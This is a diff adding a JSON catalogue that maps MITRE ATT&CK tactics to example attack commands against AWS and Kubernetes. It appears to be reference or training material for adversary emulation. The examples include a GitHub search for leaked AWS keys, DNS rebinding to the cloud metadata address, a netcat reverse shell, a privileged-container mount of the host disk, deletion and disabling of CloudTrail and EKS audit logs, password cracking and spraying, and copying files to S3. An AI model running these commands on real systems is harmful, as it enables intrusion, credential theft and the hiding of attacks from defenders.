@@ -1,0 +1,233 @@
+[
+  {
+    "key": "TA0043",
+    "name": "Reconnaissance",
+    "text": "The adversary is trying to gather information they can use to plan future operations.",
+    "url": "https://attack.mitre.org/tactics/TA0043/",
+    "techniques": [
+      {
+        "id": "T1589",
+        "name": "Gather Victim Identity Information",
+        "url": "https://attack.mitre.org/techniques/T1589/",
+        "examples": [
+          {
+            "title": "AWS Environment",
+            "text": "Try to get AWS IAM keys through the search across public repositories on GitHub.",
+            "code": "$ curl -L \\ \n-H \"Accept: application/vnd.github+json\"  \\ \n-H \"Authorization: Bearer {YOUR-TOKEN}\" \\ \n-H \"X-GitHub-Api-Version: 2022-11-28\" \\ \n\"https://api.github.com/search/code?q=aws_access_key_id\""
+          }
+        ]
+      },
+      {
+        "id": "T1596",
+        "name": "Search Open Technical Databases",
+        "url": "https://attack.mitre.org/techniques/T1596/",
+        "examples": [
+          {
+            "title": "Explore Public Sources",
+            "text": "Try to get more information about the victim's environment.",
+            "code": "https://awseye.com/"
+          }
+        ]
+      }
+    ]
+  },
+  {
+    "key": "TA0042",
+    "name": "Resource Development",
+    "text": "The adversary is trying to establish resources they can use to support operations.",
+    "url": "https://attack.mitre.org/tactics/TA0042/",
+    "techniques": [
+      {
+        "id": "T1583",
+        "name": "Acquire Infrastructure",
+        "url": "https://attack.mitre.org/techniques/T1583/",
+        "examples": [
+          {
+            "title": "DNS Server",
+            "text": "Try out  DNS Rebind technique:\n- https://lock.cmpxchg8b.com/rebinder.html",
+            "code": "$ nslookup 7f000001.a9fea9fe.rbndr.us 8.8.8.8\n    Server:         8.8.8.8 \n    Address:        8.8.8.8#53\n    \n    Non-authoritative answer: \n    Name:   7f000001.a9fea9fe.rbndr.us \n    Address: 169.254.169.254"
+          }
+        ]
+      }
+    ]
+  },
+  {
+    "key": "TA0002",
+    "name": "Execution",
+    "text": "The adversary is trying to run malicious code or instructions on a system.",
+    "url": "https://attack.mitre.org/tactics/TA0002/",
+    "techniques": [
+      {
+        "id": "T1059",
+        "name": "Command and Scripting Interpreter",
+        "url": "https://attack.mitre.org/techniques/T1059/",
+        "examples": [
+          {
+            "title": "Unix Shell",
+            "text": "Try out Reverse Shell technique.",
+            "code": "$ nc -lvp 4444 & \n\n$ nc 127.0.0.1 4444 -e /bin/bash & \n$ ps aux | grep \"nc\\|bash\" \n$ netstat -otnp | grep 4444"
+          }
+        ]
+      }
+    ]
+  },
+  {
+    "key": "TA0004",
+    "name": "Privilege Escalation",
+    "text": "The adversary is trying to gain higher-level permissions.",
+    "url": "https://attack.mitre.org/tactics/TA0004/",
+    "techniques": [
+      {
+        "id": "T1611",
+        "name": "Escape to Host",
+        "url": "https://attack.mitre.org/techniques/T1611/",
+        "examples": [
+          {
+            "title": "Mount Root File System",
+            "text": "Container should have privileges to mount root file system.",
+            "code": "securityContext:\n    privileged: true \n    capabilities: \n    add: \n        - SYS_ADMIN\n        - DAC_READ_SEARCH\n\n$ device=$(lsblk -o NAME,SIZE -d | sort -k2 -h | tail -n 1 | awk '{print $1}')\n$ mount /dev/$device /mnt/"
+          }
+        ]
+      }
+    ]
+  },
+  {
+    "key": "TA0005",
+    "name": "Stealth",
+    "text": "The adversary is trying to hide and conceal their actions, appearing as normal behavior.",
+    "url": "https://attack.mitre.org/tactics/TA0005/",
+    "techniques": [
+      {
+        "id": "T1070",
+        "name": "Indicator Removal",
+        "url": "https://attack.mitre.org/techniques/T1070/",
+        "examples": [
+          {
+            "title": "AWS CloudTrail",
+            "text": "Delete AWS CloudTrail logs in AWS S3 bucket.",
+            "code": "$ aws s3 rm s3://<bucket-name>/<optional-prefix>/ --recursive"
+          },
+          {
+            "title": "AWS EKS",
+            "text": "Delete AWS EKS audit logs.",
+            "code": "$ aws logs delete-log-group --region <region> \\ \n--log-group-name \"/aws/eks/<cluster-name>/cluster\""
+          }
+        ]
+      }
+    ]
+  },
+  {
+    "key": "TA0112",
+    "name": "Defense Impairment",
+    "text": "The adversary is trying to break security mechanisms, pipelines, and tooling so defenders can’t see or trust what’s happening.",
+    "url": "https://attack.mitre.org/tactics/TA0112/",
+    "techniques": [
+      {
+        "id": "T1685.002",
+        "name": "Disable or Modify Tools: Disable or Modify Cloud Log",
+        "url": "https://attack.mitre.org/techniques/T1685/002/",
+        "examples": [
+          {
+            "title": "AWS CloudTrail",
+            "text": "Disable AWS CloudTrail logs.",
+            "code": "$ aws cloudtrail stop-logging --region <region> --name <trail-name>"
+          },
+          {
+            "title": "AWS EKS",
+            "text": "Disable AWS EKS audit logs.",
+            "code": "$ aws eks update-cluster-config \\\n--region <region> \\\n--name <cluster-name> \\\n--logging '{\"clusterLogging\":[{\"types\":[\"audit\"],\"enabled\":false}]}'"
+          }
+        ]
+      }
+    ]
+  },
+  {
+    "key": "TA0006",
+    "name": "Credential Access",
+    "text": "The adversary is trying to steal account names and passwords.",
+    "url": "https://attack.mitre.org/tactics/TA0006/",
+    "techniques": [
+      {
+        "id": "T1110",
+        "name": "Brute Force",
+        "url": "https://attack.mitre.org/techniques/T1110/",
+        "examples": [
+          {
+            "title": "Password Cracking",
+            "text": "Try out John the Ripper password cracker.",
+            "code": "$ git clone https://github.com/openwall/john -b bleeding-jumbo john\n$ cd john/src/ \n$ ./configure \n$ make -s clean && make -sj4\n\n$ ./john ../../user_hash.list --format=Raw-SHA256 --wordlist=rockyou.txt --fork=4"
+          },
+          {
+            "title": "Password Spraying",
+            "text": "Try out GoAWSConsoleSpray tool.",
+            "code": "https://github.com/WhiteOakSecurity/GoAWSConsoleSpray\n\n$ ./GoAWSConsoleSpray -a XXXXXXXXXXXX -u users.list -p passwords.list\n  2025/02/13 13:12:33 GoAWSConsoleSpray: [18] users loaded. [18] passwords loaded. [324] potential login requests. \n  2025/02/13 13:12:33 Spraying User: arn:aws:iam::XXXXXXXXXXXX:user/alice \n  2025/02/13 13:12:46 Spraying User: arn:aws:iam::XXXXXXXXXXXX:user/bob \n  2025/02/13 13:12:58 Spraying User: arn:aws:iam::XXXXXXXXXXXX:user/carol \n  2025/02/13 13:13:11 Spraying User: arn:aws:iam::XXXXXXXXXXXX:user/dave \n  2025/02/13 13:13:15 (dave)    [+] SUCCESS:    Valid Password: Example-Passw0rd        MFA: false \n  2025/02/13 13:13:15 Spraying User: arn:aws:iam::XXXXXXXXXXXX:user/erin \n  2025/02/13 13:13:28 Spraying User: arn:aws:iam::XXXXXXXXXXXX:user/frank \n  2025/02/13 13:13:41 Spraying User: arn:aws:iam::XXXXXXXXXXXX:user/grace"
+          }
+        ]
+      }
+    ]
+  },
+  {
+    "key": "TA0007",
+    "name": "Discovery",
+    "text": "The adversary is trying to figure out your environment.",
+    "url": "https://attack.mitre.org/tactics/TA0007/",
+    "techniques": [
+      {
+        "id": "T1087",
+        "name": "Account Discovery",
+        "url": "https://attack.mitre.org/techniques/T1087/",
+        "examples": [
+          {
+            "title": "Cloud Account",
+            "text": "AWS S3 Account ID Search.",
+            "code": "$ python3 -m pip install s3-account-search"
+          }
+        ]
+      },
+      {
+        "id": "T1526",
+        "name": "Cloud Service Discovery",
+        "url": "https://attack.mitre.org/techniques/T1526/",
+        "examples": [
+          {
+            "title": "AWS Privileges Enumerator",
+            "text": "Discover available AWS services using AWS Privileges Enumerator.",
+            "code": "$ go install -v github.com/shabarkin/aws-enumerator@latest \n\n    ┌──(kali㉿kali)-[~/go/bin]\n    └─$ ./aws-enumerator enum         \n    Message:  Successful APPMESH: 0 / 1 \n    Message:  Successful AMPLIFY: 0 / 1 \n    Message:  Successful APPSYNC: 0 / 1 \n    Message:  Successful ACM: 0 / 1 \n    Message:  Successful APIGATEWAY: 0 / 8 \n    Message:  Successful ATHENA: 0 / 3 \n    Message:  Successful BATCH: 0 / 4 \n    Message:  Successful AUTOSCALING: 0 / 15 \n    Message:  Successful BACKUP: 0 / 7 \n    Message:  Successful CHIME: 0 / 1 \n    Message:  Successful CLOUD9: 0 / 2 \n    Message:  Successful CLOUDFRONT: 0 / 5 \n    Message:  Successful CLOUDFORMATION: 0 / 8 \n    Message:  Successful CLOUDDIRECTORY: 0 / 4 \n    Message:  Successful CLOUDHSMV2: 0 / 2 \n    Message:  Successful CLOUDTRAIL: 0 / 1 \n    Message:  Successful CODEBUILD: 0 / 4 \n    Message:  Successful CODECOMMIT: 1 / 2\n    Message:  Successful CLOUDSEARCH: 0 / 2 \n    Message:  Successful DATAPIPELINE: 0 / 1 \n    Message:  Successful CODEDEPLOY: 0 / 8"
+          }
+        ]
+      },
+      {
+        "id": "T1613",
+        "name": "Container and Resource Discovery",
+        "url": "https://attack.mitre.org/techniques/T1613/",
+        "examples": [
+          {
+            "title": "Kubernetes Resources Discovery",
+            "text": "Discover available Kubernetes resources using kubectl.",
+            "code": "$ kubectl auth can-i --list\n\nResources---------------------------------------Non-Resource URLs----------------------Resource Names---Verbs\nselfsubjectreviews.authentication.k8s.io--------[]-------------------------------------[]---------------[create]\nselfsubjectaccessreviews.authorization.k8s.io---[]-------------------------------------[]---------------[create]\nselfsubjectrulesreviews.authorization.k8s.io----[]-------------------------------------[]---------------[create]\npods--------------------------------------------[]-------------------------------------[]---------------[get list]\n------------------------------------------------[/.well-known/openid-configuration/]---[]---------------[get]\n------------------------------------------------[/.well-known/openid-configuration]----[]---------------[get]\n------------------------------------------------[/api/*]-------------------------------[]---------------[get]\n------------------------------------------------[/api]---------------------------------[]---------------[get]\n------------------------------------------------[/apis/*]------------------------------[]---------------[get]\n------------------------------------------------[/apis]--------------------------------[]---------------[get]\n------------------------------------------------[/healthz]-----------------------------[]---------------[get]\n------------------------------------------------[/healthz]-----------------------------[]---------------[get]\n------------------------------------------------[/livez]-------------------------------[]---------------[get]\n------------------------------------------------[/livez]-------------------------------[]---------------[get]\n------------------------------------------------[/openapi/*]---------------------------[]---------------[get]\n------------------------------------------------[/openapi]-----------------------------[]---------------[get]\n------------------------------------------------[/openid/v1/jwks/]---------------------[]---------------[get]\n------------------------------------------------[/openid/v1/jwks]----------------------[]---------------[get]\n------------------------------------------------[/readyz]------------------------------[]---------------[get]\n------------------------------------------------[/readyz]------------------------------[]---------------[get]\n------------------------------------------------[/version/]----------------------------[]---------------[get]\n------------------------------------------------[/version/]----------------------------[]---------------[get]\n------------------------------------------------[/version]-----------------------------[]---------------[get]\n------------------------------------------------[/version]-----------------------------[]---------------[get]"
+          }
+        ]
+      }
+    ]
+  },
+  {
+    "key": "TA0010",
+    "name": "Exfiltration",
+    "text": "The adversary is trying to steal data.",
+    "url": "https://attack.mitre.org/tactics/TA0010/",
+    "techniques": [
+      {
+        "id": "T1567.002",
+        "name": "Exfiltration Over Web Service: Exfiltration to Cloud Storage",
+        "url": "https://attack.mitre.org/techniques/T1567/002/",
+        "examples": [
+          {
+            "title": "AWS Environment",
+            "text": "Copy files to S3 bucket.",
+            "code": "$ aws s3 cp /path/to/local/file.txt s3://your-bucket/file.txt"
+          }
+        ]
+      }
+    ]
+  }
+]
